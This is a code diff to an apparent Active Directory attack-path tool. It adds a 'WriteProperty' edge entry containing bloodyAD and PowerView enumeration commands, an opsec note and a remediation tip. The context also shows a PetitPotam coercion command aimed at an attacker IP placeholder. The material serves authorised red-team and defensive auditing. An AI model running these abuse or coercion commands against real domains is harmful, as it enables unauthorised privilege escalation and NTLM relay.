@@ -861,6 +861,20 @@ PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLow
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToADCSRPC", "Certipy ESC11"]
   },
 
+  WriteProperty: {
+    category: "ACL Abuse",
+    mitre: "T1098 (Targeted Attribute Write)",
+    summary: "The principal can write one or more specific attributes of the target. What that allows depends on the attribute named in the evidence (for example member, servicePrincipalName, msDS-KeyCredentialLink or gPCFileSysPath).",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `# Check which attribute the ACE covers (see the evidence), then for example:\n` +
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get writable --detail | grep -i '${stripDomain(tgtName)}'`,
+    windowsAbuse: ({ tgtName }) =>
+      `Get-DomainObjectAcl -Identity '${stripDomain(tgtName)}' -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'WriteProperty' }`,
+    opsec: "Attribute changes log Event ID 5136 on the target object.",
+    remediation: "Remove the WriteProperty ACE, or scope it to an attribute that grants no control.",
+    references: ["BloodHound CE: attribute write edges"]
+  },
+
   SelfGrantDelegation: {
     category: "Delegation",
     mitre: "T1134 (S4U2Self / Constrained Delegation via Computer Control)",
@@ -913,6 +927,7 @@ export function getEdgeIntel({
     category: base.category,
     mitre: base.mitre,
     summary: proof ? `${base.summary}\n\nEvidence: ${proof}` : base.summary,
+    baseSummary: base.summary,
     linuxAbuse: linuxCmd,
     windowsAbuse: typeof base.windowsAbuse === "function" ? base.windowsAbuse(ctx) : base.windowsAbuse,
     opsec: base.opsec,
